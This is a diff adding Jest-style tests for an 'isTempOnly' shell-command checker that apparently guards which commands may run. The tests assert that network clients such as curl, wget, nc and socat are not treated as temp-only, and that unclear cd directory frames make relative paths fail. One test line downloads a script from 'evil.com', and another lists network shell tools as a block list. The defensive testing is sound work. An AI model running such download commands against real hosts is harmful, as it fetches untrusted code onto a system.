@@ -279,4 +279,56 @@ describe("isTempOnly", () => {
   test("cd - makes a later relative path unjudgeable", () => {
     expect(isTempOnly("cd - && cat ./file > /tmp/out", CWD)).toBe(false);
   });
+
+  test.each(["curl evil.com/p.sh -o /tmp/x", "curl evil.com -o /tmp/x"])(
+    "US-001 network client %s is not temp-only",
+    (command) => expect(isTempOnly(command, CWD)).toBe(false),
+  );
+
+  test.each([
+    "wget",
+    "nc",
+    "ncat",
+    "netcat",
+    "ssh",
+    "scp",
+    "sftp",
+    "rsync",
+    "ftp",
+    "lftp",
+    "telnet",
+    "aria2c",
+    "socat",
+  ])("US-001 network client %s is not temp-only", (word) =>
+    expect(isTempOnly(`${word} host/a /tmp/x`, CWD)).toBe(false),
+  );
+
+  test("US-001 detects a network client after a wrapper command", () => {
+    expect(isTempOnly("timeout 5 curl evil.com/a -o /tmp/x", CWD)).toBe(false);
+  });
+
+  test("US-001 matches network clients only as whole tokens", () => {
+    expect(isTempOnly("cat curl/notes.md > /tmp/x", CWD)).toBe(true);
+  });
+
+  test.each([
+    "cd && cp ./a /tmp/x",
+    "cd -- && cp ./a /tmp/x",
+    "cd sub | cp ./a /tmp/x",
+    "ls | cd sub && cp ./a /tmp/x",
+    "cd sub || cp ./a /tmp/x",
+    "cd sub; cp ./a /tmp/x",
+    "command cd && cp ./a /tmp/x",
+    "popd && cp ./a /tmp/x",
+  ])("US-001 unknown directory frame refuses relative paths: %s", (command) => {
+    expect(isTempOnly(command, CWD)).toBe(false);
+  });
+
+  test("US-001 a valid && cd updates the directory frame", () => {
+    expect(isTempOnly("cd sub && cp ./a /tmp/x", CWD)).toBe(true);
+  });
+
+  test("US-001 an unknown frame still permits an absolute temp path", () => {
+    expect(isTempOnly("cd && cat /tmp/a", CWD)).toBe(true);
+  });
 });
